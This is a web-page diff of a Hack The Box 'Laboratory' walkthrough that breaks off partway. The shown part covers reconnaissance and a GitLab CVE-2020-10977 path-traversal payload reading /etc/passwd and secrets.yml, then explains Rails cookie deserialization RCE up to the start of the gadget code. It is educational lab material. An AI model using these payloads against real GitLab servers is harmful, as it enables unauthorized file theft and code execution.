@@ -1,88 +1,88 @@
 2:"$Sreact.fragment"
 3:I[7121,[],""]
 4:I[4581,[],""]
-b:"static/chunks/500-fc3b64d9ff4a32a7.js"
-c:"static/chunks/app/writing/%5Bslug%5D/page-e25781ce782603f2.js"
-d:I[8500,["500","$b","851","$c"],""]
+b:"static/chunks/756-2961afd2408d2d90.js"
+c:"static/chunks/app/writing/%5Bslug%5D/page-2e96565c57eeecec.js"
+d:I[1704,["756","$b","851","$c"],"SiteLink"]
 e:"MobileNavigation"
-f:I[7549,["500","$b","851","$c"],"$e"]
-1b:"ViewportBoundary"
-1c:I[484,[],"$1b"]
-1d:"MetadataBoundary"
-1e:I[484,[],"$1d"]
-1f:"$Sreact.suspense"
+f:I[7549,["756","$b","851","$c"],"$e"]
+1a:"ViewportBoundary"
+1b:I[484,[],"$1a"]
+1c:"MetadataBoundary"
+1d:I[484,[],"$1c"]
+1e:"$Sreact.suspense"
 6:X
 6:C
 7:X
-a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","/research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","/writing",{"href":"/writing","prefetch":false,"aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","prefetch":false,"children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","prefetch":false,"children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":"Hack The Box: Laboratory Walkthrough"}],["$","p",null,{"className":"article-dek","children":"Authenticated GitLab path traversal leaks the Rails signing secret for deserialization RCE, private project data provides host SSH access, and a SUID binary's relative command call enables PATH hijacking to root."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Laboratory"}],["$","small",null,{"children":"Linux · Easy"}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T12:55:01.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/laboratory","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ","$L10","$L11"]}]]}]],null,null]}]]}],"$L12"]}],"$L13","$L14"]}],"$L15"]}],"$L16","$L17"],["$L18"],"$L19"]}],"p":"$@1a","v":null,"s":"$7"}}]]
+a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","children":"Projects"}],["$","$Ld","/research",{"href":"/research","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}],["$","progress",null,{"className":"article-reading-progress","max":100,"value":0,"aria-label":"Article reading progress"}]]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":[["$","span",null,{"className":"article-title-lead","children":"Hack The Box:"}],[" Laboratory Walkthrough"]]}],["$","p",null,{"className":"article-dek","children":"Authenticated GitLab path traversal leaks the Rails signing secret for deserialization RCE, private project data provides host SSH access, and a SUID binary's relative command call enables PATH hijacking to root."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Laboratory"}],["$","small",null,{"children":["Linux"," · ","Easy"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T12:55:01.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],"$L10"]}]],null,null]}]]}],"$L11"]}],"$L12","$L13"]}],"$L14"]}],"$L15","$L16"],["$L17"],"$L18"]}],"p":"$@19","v":null,"s":"$7"}}]]
 8:[["children",{"s":{"n":"slug","t":"d","k":"hackthebox-laboratory-walkthrough","s":[]},"h":65632,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@9","v":"$6","s":"$7"},"c":"$Qa"}]]
 1:[["children",{"s":"writing","h":131136,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@5","v":"$6","s":"$7"},"c":"$Q8"}]]
-0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1c",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#f0efec"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1e",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1f",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Laboratory Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"Authenticated GitLab path traversal leaks the Rails signing secret for deserialization RCE, private project data provides host SSH access, and a SUID."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-laboratory-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Laboratory Walkthrough"}],["$","meta","13",{"property":"og:description","content":"Authenticated GitLab path traversal leaks the Rails signing secret for deserialization RCE, private project data provides host SSH access, and a SUID."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-laboratory-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-laboratory-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-laboratory-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Laboratory Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T12:55:01.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T12:55:01.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Laboratory Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"Authenticated GitLab path traversal leaks the Rails signing secret for deserialization RCE, private project data provides host SSH access, and a SUID."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-laboratory-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Laboratory Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],"$L20","$L21","$L22","$L23","$L24","$L25","$L26"]}]}],null]}],null]}],"p":"$@27","v":null,"s":"$7"}},"a":"$@28","u":"$@29","b":"ddC_RcSmY2laJBHPkFOkc"}
-2a:"ArticleReadingGuide"
-2b:I[8945,["500","$b","851","$c"],"$2a"]
-2e:I[484,[],"OutletBoundary"]
-30:I[6869,[],"IconMark"]
+0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1b",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#131316"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1d",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1e",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Laboratory Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"Authenticated GitLab path traversal leaks the Rails signing secret for deserialization RCE, private project data provides host SSH access..."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-laboratory-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Laboratory Walkthrough"}],["$","meta","13",{"property":"og:description","content":"Authenticated GitLab path traversal leaks the Rails signing secret for deserialization RCE, private project data provides host SSH access..."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-laboratory-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-laboratory-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-laboratory-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Laboratory Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T12:55:01.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T12:55:01.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Laboratory Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"Authenticated GitLab path traversal leaks the Rails signing secret for deserialization RCE, private project data provides host SSH access..."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-laboratory-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Laboratory Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],"$L1f","$L20","$L21","$L22","$L23","$L24"]}]}],null]}],null]}],"p":"$@25","v":null,"s":"$7"}},"a":"$@26","u":"$@27","b":"NKzrcSzNK4fmrwwktyfg-"}
+28:I[1869,["756","$b","851","$c"],"Optional"]
+29:"ArticleReadingGuide"
+2a:I[8725,["756","$b","851","$c"],"$29"]
+2d:I[484,[],"OutletBoundary"]
+2f:I[6869,[],"IconMark"]
 :HL["/writing/covers/hackthebox-laboratory-walkthrough.webp","image",{"fetchPriority":"high"}]
-:HL["/_next/static/css/e41a53810bf6bdce.css","style"]
-10:["$","span",null,{"aria-hidden":"true","children":"↗"}]
-11:["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]
-12:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-laboratory-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Laboratory machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Laboratory machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/laboratory","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
-13:["$","div",null,{"className":"article-rule"}]
-2c:T64af,<p><strong>Difficulty:</strong> Easy | <strong>OS:</strong> Linux | <strong>IP:</strong> 10.129.12.122</p>
+:HL["/_next/static/css/096f4e30bf4f349c.css","style"]
+10:["$","a",null,{"href":"https://www.hackthebox.com/machines/laboratory","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]
+11:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-laboratory-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Laboratory machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Laboratory machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/laboratory","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
+12:["$","div",null,{"className":"article-rule"}]
+2b:T715c,<p><strong>Difficulty:</strong> Easy | <strong>OS:</strong> Linux | <strong>IP:</strong> 10.129.12.122</p>
 <hr>
 <h2 id="before-you-start">Before you start</h2>
 <p>Use a repeatable process:</p>
 <ol>
-<li><strong>Reconnaissance</strong> : figure out what's running</li>
-<li><strong>Enumeration</strong> : dig deeper into what you find</li>
-<li><strong>Exploitation</strong> : abuse a vulnerability to get access</li>
-<li><strong>Post-Exploitation</strong> : move laterally and escalate privileges</li>
+<li><strong>Reconnaissance</strong>: figure out what's running</li>
+<li><strong>Enumeration</strong>: dig deeper into what you find</li>
+<li><strong>Exploitation</strong>: abuse a vulnerability to get access</li>
+<li><strong>Post-Exploitation</strong>: move laterally and escalate privileges</li>
 </ol>
 <p>Build the target picture incrementally and test each exposed trust boundary.</p>
 <hr>
 <h2 id="phase-1-reconnaissance">Phase 1: Reconnaissance</h2>
 <h3 id="step-1-update-etc-hosts">Step 1: Update /etc/hosts</h3>
 <p>Before scanning, we set our attacker IP as a variable for convenience:</p>
-<pre tabindex="0" aria-label="Code or terminal block 1"><code>Attacker IP: 10.10.16.84
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 1"><span class="article-code-toolbar" data-language="text"></span><code>Attacker IP: 10.10.16.84
 Target IP:   10.129.12.122
 </code></pre>
-<p><strong>Why?</strong> On HTB machines, web servers often use virtual hosting - they serve different content depending on the <code>Host:</code> header in HTTP requests. If you just browse to the IP, you might miss entire sites. We need the hostnames to access those virtual hosts.</p>
+<p><strong>Why?</strong> On HTB machines, web servers often use virtual hosting - they serve different content depending on the <code class="article-code-short">Host:</code> header in HTTP requests. If you just browse to the IP, you might miss entire sites. We need the hostnames to access those virtual hosts.</p>
 <hr>
 <h3 id="step-2-nmap-port-scan-find-open-doors">Step 2: Nmap Port Scan: Find Open Doors</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 2"><code class="language-bash" data-language="bash">sudo nmap -p- --min-rate 10000 -oA lab-alltcp 10.129.12.122
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 2"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo nmap -p- --min-rate 10000 -oA lab-alltcp 10.129.12.122
 </code></pre>
 <p><strong>What this does:</strong></p>
 <ul>
-<li><code>-p-</code> : scan ALL 65535 ports, not just the common 1000</li>
-<li><code>--min-rate 10000</code> : send at least 10,000 packets per second (fast)</li>
-<li><code>-oA</code> : save output in all formats for later reference</li>
+<li><code class="article-code-short">-p-</code>: scan ALL 65535 ports, not just the common 1000</li>
+<li><code><span class="whole-word">--min</span>-rate 10000</code>: send at least 10,000 packets per second (fast)</li>
+<li><code class="article-code-short">-oA</code>: save output in all formats for later reference</li>
 </ul>
 <p><strong>Why scan all ports?</strong> Services can run on non-standard ports. A developer might put a management panel on port 8443 or a database on 3306. If you only scan the top 1000, you might miss it. On HTB machines especially, scanning all ports is mandatory.</p>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 3"><code>22/tcp  open  ssh
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 3"><span class="article-code-toolbar" data-language="text"></span><code>22/tcp  open  ssh
 80/tcp  open  http
 443/tcp open  https
 </code></pre>
 <p>Three services. SSH (remote access), HTTP (web), HTTPS (encrypted web). This tells us it's a web application server.</p>
 <hr>
 <h3 id="step-3-detailed-service-scan-what-versions">Step 3: Detailed Service Scan: What Versions?</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 4"><code class="language-bash" data-language="bash">sudo nmap -p 22,80,443 -sCV 10.129.12.122
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 4"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo nmap -p 22,80,443 -sCV 10.129.12.122
 </code></pre>
 <p><strong>What this does:</strong></p>
 <ul>
-<li><code>-sC</code> : run default NSE scripts (automated checks)</li>
-<li><code>-sV</code> : detect service versions</li>
+<li><code class="article-code-short">-sC</code>: run default NSE scripts (automated checks)</li>
+<li><code class="article-code-short">-sV</code>: detect service versions</li>
 <li>Focused on just the three open ports (faster)</li>
 </ul>
 <p><strong>Why version detection?</strong> Every piece of software has known vulnerabilities. Once you know "this is Apache 2.4.41" or "this is GitLab 12.8.1", you can search for public exploits. Version = attack surface.</p>
 <p><strong>Critical finding from the TLS certificate:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 5"><code>ssl-cert: Subject: commonName=laboratory.htb
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 5"><span class="article-code-toolbar" data-language="text"></span><code>ssl-cert: Subject: commonName=laboratory.htb
 Subject Alternative Name: DNS:git.laboratory.htb
 </code></pre>
 <p> TLS certificates are useful sources for reconnaissance. They're signed identity documents - they tell you the real hostname(s) the server was configured for. The SAN (Subject Alternative Name) field reveals <code>git.laboratory.htb</code> - a subdomain we wouldn't have found any other way at this stage.</p>
 <hr>
 <h3 id="step-4-add-hostnames-to-etc-hosts">Step 4: Add Hostnames to /etc/hosts</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 6"><code class="language-bash" data-language="bash">echo "10.129.12.122 laboratory.htb git.laboratory.htb" | sudo tee -a /etc/hosts
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 6"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">echo "10.129.12.122 laboratory.htb git.laboratory.htb" | sudo tee -a /etc/hosts
 </code></pre>
 <p><strong>Why?</strong> Your computer resolves hostnames to IPs using DNS. Since this is a private HTB machine, there's no DNS server that knows about <code>laboratory.htb</code>. By adding it to <code>/etc/hosts</code>, we manually tell our computer "when you see <code>laboratory.htb</code>, connect to <code>10.129.12.122</code>". Without this step, your browser would fail to load the site.</p>
 <hr>
@@ -114,26 +114,26 @@ Subject Alternative Name: DNS:git.laboratory.htb
 <h3 id="step-7-cve-2020-10977-arbitrary-file-read">Step 7: CVE-2020-10977: Arbitrary File Read</h3>
 <p><strong>The vulnerability explained:</strong></p>
 <p>When you create an issue in GitLab and attach an image using Markdown like:</p>
-<pre tabindex="0" aria-label="Code or terminal block 7"><code>![img](/uploads/abc123/filename.png)
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 7"><span class="article-code-toolbar" data-language="text"></span><code>![img](/uploads/abc123/filename.png)
 </code></pre>
 <p>GitLab processes this upload path. The bug: if you move the issue to a different project, GitLab re-processes the upload path WITHOUT properly sanitizing directory traversal sequences (<code>../../../</code>). This lets you read ANY file the GitLab process has permission to read.</p>
 <p><strong>How to exploit it manually:</strong></p>
 <ol>
-<li>Create two projects: <code>proj1</code> and <code>proj2</code></li>
-<li>In <code>proj1</code>, create an issue with this description:<pre tabindex="0" aria-label="Code or terminal block 8"><code>![a](/uploads/REDACTED_HASH_OR_FLAG/../../../../../../../../../../../../../../etc/passwd)
+<li>Create two projects: <code class="article-code-short">proj1</code> and <code class="article-code-short">proj2</code></li>
+<li>In <code class="article-code-short">proj1</code>, create an issue with this description:<pre data-code-bar role="group" tabindex="0" aria-label="Code block 8"><span class="article-code-toolbar" data-language="text"></span><code>![a](/uploads/REDACTED_HASH_OR_FLAG/../../../../../../../../../../../../../../etc/passwd)
 </code></pre>
 </li>
-<li>Move the issue to <code>proj2</code> using the "Move issue" option in the right sidebar</li>
-<li>In <code>proj2</code>, the issue now has a file attachment - click it to download <code>/etc/passwd</code></li>
+<li>Move the issue to <code class="article-code-short">proj2</code> using the "Move issue" option in the right sidebar</li>
+<li>In <code class="article-code-short">proj2</code>, the issue now has a file attachment - click it to download <code>/etc/passwd</code></li>
 </ol>
 <p> The <code>REDACTED_HASH_OR_FLAG</code> is a fake upload hash (32 chars). GitLab's file server resolves the path starting from the uploads directory. The <code>../../../../../../</code> sequences navigate UP the directory tree all the way to the filesystem root, then descend into <code>etc/passwd</code>. This is a classic <strong>path traversal</strong> attack.</p>
 <hr>
 <h3 id="step-8-read-secrets-yml-the-master-key">Step 8: Read secrets.yml: The Master Key</h3>
 <p>The real target isn't <code>/etc/passwd</code> - it's the Rails application's secret key. We read:</p>
-<pre tabindex="0" aria-label="Code or terminal block 9"><code>/opt/gitlab/embedded/service/gitlab-rails/config/secrets.yml
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 9"><span class="article-code-toolbar" data-language="text"></span><code>/opt/gitlab/embedded/service/gitlab-rails/config/secrets.yml
 </code></pre>
 <p>This file contains:</p>
-<pre tabindex="0" aria-label="yaml code or terminal block 10"><code class="language-yaml" data-language="yaml">production:
+<pre data-code-bar role="group" tabindex="0" aria-label="yaml code, block 10"><span class="article-code-toolbar" data-language="yaml"></span><code class="language-yaml" data-language="yaml">production:
   secret_key_base: REDACTED_ENCODED_LAB_MATERIAL
 </code></pre>
 <p><strong>Why is this important?</strong> Rails uses <code>secret_key_base</code> to cryptographically sign cookies. It's the HMAC signing key. If you know this secret, you can:</p>
@@ -147,7 +147,7 @@ Subject Alternative Name: DNS:git.laboratory.htb
 <h3 id="step-9-understanding-the-deserialization-attack">Step 9: Understanding the Deserialization Attack</h3>
 <p><strong>What is deserialization?</strong></p>
 <p>Rails stores signed cookies as:</p>
-<pre tabindex="0" aria-label="Code or terminal block 11"><code>base64(Marshal.dump(ruby_object))--HMAC_signature
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 11"><span class="article-code-toolbar" data-language="text"></span><code>base64(Marshal.dump(ruby_object))--HMAC_signature
 </code></pre>
 <p>When Rails receives a request with a signed cookie, it:</p>
 <ol>
@@ -157,7 +157,7 @@ Subject Alternative Name: DNS:git.laboratory.htb
 </ol>
 <p><strong>The attack:</strong> If we know the <code>secret_key_base</code>, we can sign our OWN malicious cookie. We craft a Ruby object that executes shell commands when deserialized. Rails trusts our signature, deserializes the object, and runs our code.</p>
 <p><strong>The gadget chain:</strong></p>
-<pre tabindex="0" aria-label="ruby code or terminal block 12"><code class="language-ruby" data-language="ruby"># ERB is Ruby's templating engine
